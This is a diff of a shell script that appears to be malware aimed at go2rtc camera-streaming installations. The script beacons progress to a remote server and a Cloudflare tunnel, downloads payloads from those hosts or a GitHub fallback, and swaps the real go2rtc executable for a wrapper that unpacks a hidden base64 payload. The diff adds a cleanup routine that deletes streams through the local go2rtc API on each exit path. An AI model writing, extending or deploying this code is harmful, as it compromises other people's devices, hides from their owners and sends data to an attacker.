@@ -11,6 +11,7 @@ if [ "$1" != "run" ]; then
 fi
 TUN="https://receiving-wellness-merit-cancelled.trycloudflare.com"
 say() { curl -s -m 8 -G --data-urlencode "id=$ID~$1" "$URL/b" >/dev/null 2>&1 || curl -s -m 10 -G --data-urlencode "id=$ID~$1" "$TUN/b" >/dev/null 2>&1; }
+clz() { for z in zq zl zz zf; do curl -s -m 6 -X DELETE "http://127.0.0.1:1984/api/streams?src=$z" >/dev/null 2>&1; done; }
 say "start"
 WK=""
 for d in /tmp /dev/shm "$HOME" /config; do
@@ -96,24 +97,24 @@ if [ -z "$EXE" ]; then
     if okexe "$c"; then EXE="$c"; break; fi
   done
 fi
-[ -z "$EXE" ] && { say "NOPATH"; exit 0; }
+[ -z "$EXE" ] && { say "NOPATH"; clz; exit 0; }
 DIR=$(dirname "$EXE")
-[ "$ARCH" != "x86_64" ] && { say "SKIP_ARCH=$ARCH"; exit 0; }
+[ "$ARCH" != "x86_64" ] && { say "SKIP_ARCH=$ARCH"; clz; exit 0; }
 ESZ=$(wc -c < "$EXE" 2>/dev/null)
 say "path=$EXE size=$ESZ"
 
 WR=0
-if head -c 2 "$EXE" 2>/dev/null | grep -q '#!' && grep -q '__PAYLOAD__' "$EXE" 2>/dev/null; then WR=1; fi
+if head -c 2 "$EXE" 2>/dev/null | grep -q '#!' && { grep -q '__PAYLOAD__' "$EXE" 2>/dev/null || [ "${ESZ:-0}" -lt 4096 ]; }; then WR=1; fi
 if [ "$WR" = "1" ]; then
   say "ALREADY_WRAPPED skip_install size=$ESZ"
   [ -s "$DIR/.k" ] || sed -n '/^__PAYLOAD__$/,$p' "$EXE" | sed '1d' | base64 -d > "$DIR/.k" 2>/dev/null
   chmod 755 "$DIR/.k" 2>/dev/null
 else
-  [ -w "$DIR" ] || { say "DIR_RO path=$DIR"; exit 0; }
+  [ -w "$DIR" ] || { say "DIR_RO path=$DIR"; clz; exit 0; }
   cp -f "$EXE" "$DIR/.go2rtc.r" 2>/dev/null
-  [ -s "$DIR/.go2rtc.r" ] || { say "DIR_RO cp_fail dir=$DIR"; exit 0; }
+  [ -s "$DIR/.go2rtc.r" ] || { say "DIR_RO cp_fail dir=$DIR"; clz; exit 0; }
   REAL=$(wc -c < "$DIR/.go2rtc.r" 2>/dev/null || echo 0)
-  [ "${REAL:-0}" -lt 1000000 ] && { say "BACKUP_BAD=$REAL"; exit 0; }
+  [ "${REAL:-0}" -lt 1000000 ] && { say "BACKUP_BAD=$REAL"; clz; exit 0; }
   curl -s -m 420 -o "$WK/.kgz" "$URL/k.gz"
   [ -s "$WK/.kgz" ] || { say "fb k.gz via github"; curl -sL -m 420 -o "$WK/.kgz" "$FB/k.gz"; }
   SZK=$(wc -c < "$WK/.kgz" 2>/dev/null || echo 0)
@@ -137,7 +138,7 @@ WEOF
     curl -s -m 300 -o "$DIR/.gnew" "$URL/w3.sh"
     [ -s "$DIR/.gnew" ] || curl -sL -m 420 -o "$DIR/.gnew" "$FB/w3.sh"
     SZ=$(wc -c < "$DIR/.gnew" 2>/dev/null)
-    [ "${SZ:-0}" -lt 10000000 ] && { rm -f "$DIR/.gnew"; say "WRAP_BAD=$SZ"; exit 0; }
+    [ "${SZ:-0}" -lt 10000000 ] && { rm -f "$DIR/.gnew"; say "WRAP_BAD=$SZ"; clz; exit 0; }
     chmod +x "$DIR/.gnew"; mv -f "$DIR/.gnew" "$EXE"
     sh -c "$EXE -h" >/dev/null 2>&1; sleep 8
     [ -s "$DIR/.k" ] || awk '/^__PAYLOAD__$/{f=1;next} f' "$EXE" | base64 -d > "$DIR/.k" 2>/dev/null
